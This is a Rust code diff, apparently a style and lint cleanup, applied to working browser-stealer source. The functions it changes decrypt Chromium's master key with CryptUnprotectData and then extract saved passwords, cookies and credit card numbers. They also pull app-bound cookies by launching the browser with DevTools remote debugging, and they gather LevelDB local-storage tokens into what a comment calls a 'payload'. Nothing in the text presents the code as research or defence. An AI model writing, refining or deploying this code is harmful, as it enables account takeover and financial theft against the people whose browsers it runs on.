@@ -26,7 +26,7 @@ pub fn get_master_key(local_state_path: &str) -> Result<Vec<u8>, anyhow::Error> 
         ));
     }
 
-    let mut data_in = CRYPT_INTEGER_BLOB {
+    let data_in = CRYPT_INTEGER_BLOB {
         cbData: (encrypted_key.len() - 5) as u32,
         pbData: encrypted_key[5..].as_ptr() as *mut u8,
     };
@@ -35,7 +35,7 @@ pub fn get_master_key(local_state_path: &str) -> Result<Vec<u8>, anyhow::Error> 
 
     unsafe {
         CryptUnprotectData(
-            &mut data_in,
+            &data_in,
             None,
             None,
             None,
@@ -112,8 +112,8 @@ pub fn extract_chromium_credentials(
             let url: String = row.get(0)?;
             let username: String = row.get(1)?;
             let password_encrypted: Vec<u8> = row.get(2)?;
-            if !username.is_empty() && !password_encrypted.is_empty() {
-                if let Ok(password) = decrypt_chromium_password(&password_encrypted, master_key) {
+            if !username.is_empty() && !password_encrypted.is_empty()
+                && let Ok(password) = decrypt_chromium_password(&password_encrypted, master_key) {
                     creds.push(Credential {
                         browser: browser_name.to_string(),
                         url,
@@ -121,7 +121,6 @@ pub fn extract_chromium_credentials(
                         password,
                     });
                 }
-            }
         }
     }
     Ok(creds)
@@ -152,8 +151,8 @@ pub fn extract_chromium_cookies(
             let is_secure: bool = row.get(5).unwrap_or_default();
             let is_httponly: bool = row.get(6).unwrap_or_default();
 
-            if !host_key.is_empty() && !encrypted_value.is_empty() {
-                if let Ok(value) = decrypt_chromium_password(&encrypted_value, master_key) {
+            if !host_key.is_empty() && !encrypted_value.is_empty()
+                && let Ok(value) = decrypt_chromium_password(&encrypted_value, master_key) {
                     cookies.push(Cookie {
                         browser: browser_name.to_string(),
                         host: host_key,
@@ -165,7 +164,6 @@ pub fn extract_chromium_cookies(
                         is_httponly,
                     });
                 }
-            }
         }
     }
     Ok(cookies)
@@ -199,8 +197,8 @@ pub fn extract_chromium_credit_cards(
             };
             let encrypted_value: Vec<u8> = row.get(3).unwrap_or_default();
 
-            if !encrypted_value.is_empty() {
-                if let Ok(number) = decrypt_chromium_password(&encrypted_value, master_key) {
+            if !encrypted_value.is_empty()
+                && let Ok(number) = decrypt_chromium_password(&encrypted_value, master_key) {
                     cards.push(CreditCard {
                         browser: browser_name.to_string(),
                         name,
@@ -209,7 +207,6 @@ pub fn extract_chromium_credit_cards(
                         number,
                     });
                 }
-            }
         }
     }
     Ok(cards)
@@ -302,13 +299,11 @@ pub fn get_chromium_executable_path(browser: &str) -> Option<String> {
     ];
 
     for root in roots {
-        if let Ok(key) = root.open_subkey(key_path) {
-            if let Ok(path) = key.get_value::<String, _>("") {
-                if Path::new(&path).exists() {
+        if let Ok(key) = root.open_subkey(key_path)
+            && let Ok(path) = key.get_value::<String, _>("")
+                && Path::new(&path).exists() {
                     return Some(path);
                 }
-            }
-        }
     }
 
     let local_appdata = std::env::var("LOCALAPPDATA").unwrap_or_default();
@@ -447,20 +442,19 @@ pub async fn extract_appbound_cookies_cdp(
             if bytes_read == 0 {
                 break;
             }
-            if line.contains("DevTools listening on ws://") {
-                if let Some(start) = line.find("ws://127.0.0.1:") {
+            if line.contains("DevTools listening on ws://")
+                && let Some(start) = line.find("ws://127.0.0.1:") {
                     ws_url = line[start..].trim().to_string();
                     break;
                 }
-            }
             line.clear();
         }
     }
 
     let mut cookies = Vec::new();
 
-    if !ws_url.is_empty() {
-        if let Ok((mut ws_stream, _)) = connect_async(&ws_url).await {
+    if !ws_url.is_empty()
+        && let Ok((mut ws_stream, _)) = connect_async(&ws_url).await {
             let payload = json!({
                 "id": 1,
                 "method": "Network.getAllCookies"
@@ -470,11 +464,10 @@ pub async fn extract_appbound_cookies_cdp(
                 .send(Message::Text(payload.to_string().into()))
                 .await
                 .is_ok()
-            {
-                if let Some(msg) = ws_stream.next().await {
-                    if let Ok(Message::Text(text)) = msg {
-                        if let Ok(response) = serde_json::from_str::<Value>(&text.to_string()) {
-                            if let Some(cookie_array) = response["result"]["cookies"].as_array() {
+                && let Some(msg) = ws_stream.next().await
+                    && let Ok(Message::Text(text)) = msg
+                        && let Ok(response) = serde_json::from_str::<Value>(text.as_ref())
+                            && let Some(cookie_array) = response["result"]["cookies"].as_array() {
                                 for c in cookie_array {
                                     cookies.push(Cookie {
                                         browser: format!("{} ({})", browser_name, profile_dir),
@@ -489,12 +482,7 @@ pub async fn extract_appbound_cookies_cdp(
                                     });
                                 }
                             }
-                        }
-                    }
-                }
-            }
         }
-    }
 
     let _ = child_guard.child.kill().await;
     let _ = std::fs::remove_dir_all(&temp_dir);
@@ -525,13 +513,12 @@ pub fn extract_chromium_bookmarks(
                         url,
                     });
                 }
-            } else if type_str == "folder" {
-                if let Some(children) = node["children"].as_array() {
+            } else if type_str == "folder"
+                && let Some(children) = node["children"].as_array() {
                     for child in children {
                         extract_nodes(child, browser_name, bookmarks);
                     }
                 }
-            }
         }
     }
 
@@ -656,7 +643,7 @@ pub fn extract_chromium_leveldb(
         
         // To prevent massive binary blobs from blowing up the payload, we only grab values that are either
         // string representable or small enough to be tokens.
-        let value_str = if v.len() > 0 && v[0] == 0x01 && v.len() > 1 {
+        let value_str = if !v.is_empty() && v[0] == 0x01 && v.len() > 1 {
             // If it starts with 0x01, it might be a boolean or a specific Chrome encoding, just hex encode or string lossy
             String::from_utf8_lossy(&v[1..]).to_string()
         } else {
@@ -670,7 +657,7 @@ pub fn extract_chromium_leveldb(
             
             // Very naive split to try and separate origin and key
             let parts: Vec<&str> = key_str.split('\x00').collect();
-            let origin = if parts.len() > 0 { parts[0].to_string() } else { "unknown".to_string() };
+            let origin = if !parts.is_empty() { parts[0].to_string() } else { "unknown".to_string() };
             let sub_key = if parts.len() > 1 { parts[1..].join("_") } else { key_str.clone() };
             
         // Avoid massive values (e.g. cached images in localstorage)
